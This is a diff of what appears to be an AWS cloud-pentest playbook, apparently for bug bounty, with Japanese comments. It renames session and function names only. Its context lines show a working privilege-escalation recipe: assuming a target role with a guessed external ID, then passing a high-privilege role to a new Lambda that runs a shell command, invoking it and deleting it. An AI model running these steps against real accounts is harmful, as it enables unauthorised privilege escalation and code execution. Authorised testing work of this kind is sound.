@@ -20,7 +20,7 @@ cloudfox aws -p <profile> all-checks
 
 ```
 aws sts assume-role --role-arn <target_role> \
-  --role-session-name bb-hunter-test \
+  --role-session-name naze-test \
   --external-id "guess-or-blank"
 
 # 取得した credentials で sts:GetCallerIdentity を呼んで確認
@@ -57,11 +57,11 @@ aws iam simulate-principal-policy \
 ZIP=$(mktemp).zip
 echo 'def lambda_handler(e,c): import os; return os.popen("id").read()' > /tmp/h.py
 zip "$ZIP" /tmp/h.py
-aws lambda create-function --function-name bb-hunter-pe \
+aws lambda create-function --function-name naze-pe \
   --runtime python3.11 --role <high_priv_role_arn> \
   --handler h.lambda_handler --zip-file "fileb://$ZIP"
-aws lambda invoke --function-name bb-hunter-pe /tmp/out.json
-aws lambda delete-function --function-name bb-hunter-pe   # 後始末必須
+aws lambda invoke --function-name naze-pe /tmp/out.json
+aws lambda delete-function --function-name naze-pe   # 後始末必須
 
 # 別 primitive: ec2:RunInstances --iam-instance-profile, glue:CreateDevEndpoint,
 # cloudformation:CreateStack with custom resource, etc.
